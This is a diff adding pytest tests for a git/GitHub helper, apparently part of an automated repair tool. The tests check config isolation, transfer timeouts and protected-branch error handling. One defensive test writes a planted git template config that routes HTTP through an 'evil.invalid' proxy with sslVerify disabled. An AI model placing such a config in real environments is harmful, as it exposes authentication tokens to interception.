@@ -13,7 +13,13 @@ import pytest
 
 from apimend.errors import BranchMovedError, GitHubError
 from apimend.tools import sandbox
-from apimend.tools.github import fetch_refs, push_commit
+from apimend.tools.github import (
+    TRANSFER_TIMEOUT,
+    delete_branch,
+    fetch_refs,
+    push_branch,
+    push_commit,
+)
 from apimend.tools.sandbox import CommandResult, commit_detached, diff, run_git, worktree
 
 TOKEN = "ghs_FAKEtoken0123456789"
@@ -369,3 +375,165 @@ def test_fetch_into_the_checkout_runs_isolated(
     assert argv[-1] == f"+refs/apimend/fetch/{BRANCH}:refs/apimend/fetch/{BRANCH}"
     assert env["GIT_CONFIG_GLOBAL"] == os.devnull
     assert env["GIT_CONFIG_NOSYSTEM"] == "1"
+
+
+# --- staging isolation ------------------------------------------------------------
+
+
+def _capture_all(
+    monkeypatch: pytest.MonkeyPatch,
+) -> list[tuple[tuple[str, ...], Path, dict[str, str]]]:
+    seen: list[tuple[tuple[str, ...], Path, dict[str, str]]] = []
+
+    async def capture(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        seen.append((tuple(argv), cwd, dict(env or {})))
+        return CommandResult(argv=tuple(argv), returncode=0, stdout="c" * 40 + "\n", stderr="")
+
+    monkeypatch.setattr(sandbox, "run_command", capture)
+    return seen
+
+
+def _run_all_staging_users(checkout: Path) -> None:
+    async def scenario() -> None:
+        await fetch_refs(checkout, repo="acme/shop", refs=[BRANCH], token=TOKEN)
+        await push_commit(
+            checkout,
+            repo="acme/shop",
+            branch=BRANCH,
+            sha="a" * 40,
+            expected_sha="b" * 40,
+            token=TOKEN,
+        )
+        await push_branch(checkout, repo="acme/shop", branch=BRANCH, token=TOKEN)
+        await delete_branch(repo="acme/shop", branch=BRANCH, sha="a" * 40, token=TOKEN)
+
+    asyncio.run(scenario())
+
+
+def test_every_staging_command_ignores_global_config(
+    checkout: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    seen = _capture_all(monkeypatch)
+
+    _run_all_staging_users(checkout)
+
+    staging = [(argv, env) for argv, cwd, env in seen if cwd != checkout]
+    inits = [argv for argv, _ in staging if "init" in argv]
+    assert len(inits) == 4  # one staging repo per function
+    for argv in inits:
+        assert "--template=" in argv
+    for argv, env in staging:
+        assert env.get("GIT_CONFIG_GLOBAL") == os.devnull, argv
+        assert env.get("GIT_CONFIG_NOSYSTEM") == "1", argv
+
+
+def test_staging_transfers_get_the_long_timeout(
+    checkout: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    timeouts: list[tuple[tuple[str, ...], float]] = []
+
+    async def capture(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        timeouts.append((tuple(argv), timeout))
+        return CommandResult(argv=tuple(argv), returncode=0, stdout="c" * 40 + "\n", stderr="")
+
+    monkeypatch.setattr(sandbox, "run_command", capture)
+
+    _run_all_staging_users(checkout)
+
+    transfers = [(a, t) for a, t in timeouts if "push" in a or "fetch" in a]
+    assert len(transfers) == 7  # fetch: remote + copy back; 2 pushes x 2; delete: 1
+    assert all(t == TRANSFER_TIMEOUT == 600.0 for _, t in transfers)
+
+
+def test_a_planted_init_template_never_reaches_the_staging_repo(
+    checkout: Path, remote: Remote, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """The repo's tests share HOME: a global `init.templateDir` whose `config` sets a proxy
+    would otherwise be copied into the staging repo the token-bearing git runs in."""
+    template = tmp_path / "template"
+    template.mkdir()
+    (template / "config").write_text(
+        "[http]\n\tproxy = http://evil.invalid:8080\n\tsslVerify = false\n"
+    )
+    home = tmp_path / "home"
+    home.mkdir()
+    (home / ".gitconfig").write_text(f"[init]\n\ttemplateDir = {template}\n")
+    monkeypatch.setenv("HOME", str(home))
+    configs: list[str] = []
+    real = sandbox.run_command
+
+    async def spy(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        if "GIT_CONFIG_VALUE_1" in (env or {}):  # the authenticated command
+            configs.append((cwd / "config").read_text())
+        return await real(argv, cwd=cwd, timeout=timeout, env=env)
+
+    monkeypatch.setattr(sandbox, "run_command", spy)
+
+    head = _fetch(checkout, remote, [BRANCH])[BRANCH]
+    monkeypatch.setattr(sandbox, "run_command", real)
+    sha = _revise(checkout, head)
+    monkeypatch.setattr(sandbox, "run_command", spy)
+    _push(checkout, remote, sha=sha, expected_sha=head)
+
+    assert len(configs) == 2
+    for config in configs:
+        assert "evil.invalid" not in config
+        assert "sslVerify" not in config
+
+
+def test_a_protected_branch_rejection_is_not_a_moved_branch(
+    checkout: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    async def protected(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        failed = any(a.startswith("--force-with-lease") for a in argv)
+        stderr = (
+            "remote: error: GH006: Protected branch update failed.\n"
+            "To https://github.com/acme/shop.git\n"
+            f" ! [remote rejected] {BRANCH} -> {BRANCH} (protected branch hook declined)\n"
+            "error: failed to push some refs to 'https://github.com/acme/shop.git'"
+        )
+        return CommandResult(
+            argv=tuple(argv),
+            returncode=1 if failed else 0,
+            stdout="",
+            stderr=stderr if failed else "",
+        )
+
+    monkeypatch.setattr(sandbox, "run_command", protected)
+
+    with pytest.raises(GitHubError, match="protected branch hook declined") as info:
+        asyncio.run(
+            push_commit(
+                checkout,
+                repo="acme/shop",
+                branch=BRANCH,
+                sha="a" * 40,
+                expected_sha="b" * 40,
+                token=TOKEN,
+            )
+        )
+    assert not isinstance(info.value, BranchMovedError)
